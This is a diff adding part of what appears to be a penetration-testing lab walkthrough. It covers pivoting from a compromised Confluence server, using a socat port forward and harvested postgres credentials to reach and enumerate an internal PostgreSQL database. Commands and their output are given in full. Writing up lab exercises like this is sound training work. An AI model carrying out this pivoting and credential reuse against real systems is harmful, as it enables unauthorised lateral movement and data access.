@@ -68,3 +68,102 @@ From the output above, there are stored psql credentials. This can be used for p
 ###     <property name="hibernate.connection.url">jdbc:postgresql://10.4.126.215:5432/confluence</property>
 ###     <property name="hibernate.connection.username">postgres</property>
 <-----SNIPPET----->
+
+Enumerating the network interfaces, there is an interface to another network where the psql DB is running:
+
+`confluence@confluence01:/opt/atlassian/confluence/bin$ ip addr
+ip addr
+1: lo: <LOOPBACK,UP,LOWER_UP> mtu 65536 qdisc noqueue state UNKNOWN group default qlen 1000
+    link/loopback 00:00:00:00:00:00 brd 00:00:00:00:00:00
+    inet 127.0.0.1/8 scope host lo
+       valid_lft forever preferred_lft forever
+    inet6 ::1/128 scope host 
+       valid_lft forever preferred_lft forever
+4: ens192: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc mq state UP group default qlen 1000
+    link/ether 00:50:56:bf:b2:e1 brd ff:ff:ff:ff:ff:ff
+    inet 192.168.126.63/24 brd 192.168.126.255 scope global ens192
+       valid_lft forever preferred_lft forever
+5: ens224: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc mq state UP group default qlen 1000
+    link/ether 00:50:56:bf:bc:06 brd ff:ff:ff:ff:ff:ff
+    inet 10.4.126.63/24 brd 10.4.126.255 scope global ens224
+       valid_lft forever preferred_lft forever
+`
+
+Establish a Socat port forwarding on the confluence server since Socat is installed.
+
+confluence@confluence01:/opt/atlassian/confluence/bin$ dpkg -l | grep -i socat   
+dpkg: warning: failed to open configuration file '/root/.dpkg.cfg' for reading: Permission denied
+ii  socat                                 1.7.3.3-2                         amd64        multipurpose relay for bidirectional data transfer
+
+
+`confluence@confluence01:/opt/atlassian/confluence/bin$ socat -ddd TCP-LISTEN:2345,fork TCP:10.4.126.215:5432
+<cat -ddd TCP-LISTEN:2345,fork TCP:10.4.126.215:5432   
+2025/03/01 17:22:46 socat[3923] I socat by Gerhard Rieger and contributors - see www.dest-unreach.org
+2025/03/01 17:22:46 socat[3923] I This product includes software developed by the OpenSSL Project for use in the OpenSSL Toolkit. (http://www.openssl.org/)
+2025/03/01 17:22:46 socat[3923] I This product includes software written by Tim Hudson (tjh@cryptsoft.com)
+2025/03/01 17:22:46 socat[3923] I setting option "fork" to 1
+2025/03/01 17:22:46 socat[3923] I socket(2, 1, 6) -> 5
+2025/03/01 17:22:46 socat[3923] I starting accept loop
+2025/03/01 17:22:46 socat[3923] N listening on AF=2 0.0.0.0:2345
+`
+
+Test the connectivity from Kali machine using curl:
+
+curl 192.168.126.63:2345
+
+Success:
+
+`
+┌──(jigs㉿kali)-[~]
+└─$ curl -v 192.168.126.63:2345
+*   Trying 192.168.126.63:2345...
+* Connected to 192.168.126.63 (192.168.126.63) port 2345
+* using HTTP/1.x
+> GET / HTTP/1.1
+> Host: 192.168.126.63:2345
+> User-Agent: curl/8.11.1
+> Accept: */*
+> 
+* Request completely sent off
+* Empty reply from server
+* shutting down connection #0
+curl: (52) Empty reply from server`
+
+Connect to the confluence server using psql command with the psql credentials identified earlier:
+
+`└─$ psql -h 192.168.126.63 -p 2345 -U postgres
+Password for user postgres: 
+psql (17.2 (Debian 17.2-1), server 12.12 (Ubuntu 12.12-0ubuntu0.20.04.1))
+SSL connection (protocol: TLSv1.3, cipher: TLS_AES_256_GCM_SHA384, compression: off, ALPN: none)
+Type "help" for help.
+
+postgres=#
+`
+
+List all databases:
+
+`postgres-# \l
+                                                      List of databases
+    Name    |  Owner   | Encoding | Locale Provider |   Collate   |    Ctype    | Locale | ICU Rules |   Access privileges   
+------------+----------+----------+-----------------+-------------+-------------+--------+-----------+-----------------------
+ confluence | postgres | UTF8     | libc            | en_US.UTF-8 | en_US.UTF-8 |        |           | 
+ postgres   | postgres | UTF8     | libc            | en_US.UTF-8 | en_US.UTF-8 |        |           | 
+ template0  | postgres | UTF8     | libc            | en_US.UTF-8 | en_US.UTF-8 |        |           | =c/postgres          +
+            |          |          |                 |             |             |        |           | postgres=CTc/postgres
+ template1  | postgres | UTF8     | libc            | en_US.UTF-8 | en_US.UTF-8 |        |           | =c/postgres          +
+            |          |          |                 |             |             |        |           | postgres=CTc/postgres
+(4 rows)
+
+postgres-# 
+`
+
+Select the confluence database and enumerate:
+
+`postgres-# \c confluence
+psql (17.2 (Debian 17.2-1), server 12.12 (Ubuntu 12.12-0ubuntu0.20.04.1))
+SSL connection (protocol: TLSv1.3, cipher: TLS_AES_256_GCM_SHA384, compression: off, ALPN: none)
+You are now connected to database "confluence" as user "postgres".
+confluence-# 
+`
+
+[Confluence Database documentation](https://confluence.atlassian.com/doc/confluence-data-model-127369837.html)
